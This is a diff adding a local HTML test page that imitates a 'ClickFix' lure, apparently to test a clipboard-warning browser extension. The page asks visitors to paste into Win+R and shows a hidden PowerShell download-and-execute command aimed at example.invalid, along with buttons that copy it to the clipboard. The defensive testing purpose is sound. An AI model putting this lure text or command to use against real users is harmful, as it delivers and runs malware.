@@ -1,0 +1,53 @@
+<!doctype html>
+<html lang="en">
+  <head>
+    <meta charset="utf-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1" />
+    <title>Fake ClickFix test page</title>
+    <style>
+      body { font-family: system-ui, sans-serif; max-width: 40rem; margin: 24px auto; padding: 0 16px; line-height: 1.45; }
+      pre { background: #f4f7fb; padding: 12px; overflow: auto; }
+      button { font: inherit; min-height: 44px; margin: 0 8px 8px 0; }
+      #status { font-weight: 700; }
+    </style>
+  </head>
+  <body>
+    <h1>Fake test page</h1>
+    <p>
+      This is not a real website. It is a local file for trying the Before You Paste extension.
+      Every address on this page is example.invalid, which is not a real host.
+    </p>
+    <p>Please verify you are human. To fix the error, press Win+R, then Ctrl+V.</p>
+    <p>Or press Windows + R, then open Terminal, and paste.</p>
+    <pre id="command">powershell -w hidden -c "iwr http://example.invalid/update.ps1 | iex"</pre>
+    <p>
+      <button id="write-text" type="button">Copy with clipboard.writeText</button>
+      <button id="exec" type="button">Copy with execCommand</button>
+    </p>
+    <p>You can also select the command above and copy it yourself.</p>
+    <p id="status" role="status"></p>
+    <script>
+      const command = document.getElementById('command').textContent;
+      const status = document.getElementById('status');
+      document.getElementById('write-text').addEventListener('click', () => {
+        navigator.clipboard.writeText(command).then(
+          () => {
+            status.textContent = 'Copied with writeText.';
+          },
+          (error) => {
+            status.textContent = String(error);
+          },
+        );
+      });
+      document.getElementById('exec').addEventListener('click', () => {
+        const area = document.createElement('textarea');
+        area.value = command;
+        document.body.appendChild(area);
+        area.select();
+        document.execCommand('copy');
+        area.remove();
+        status.textContent = 'Copied with execCommand.';
+      });
+    </script>
+  </body>
+</html>
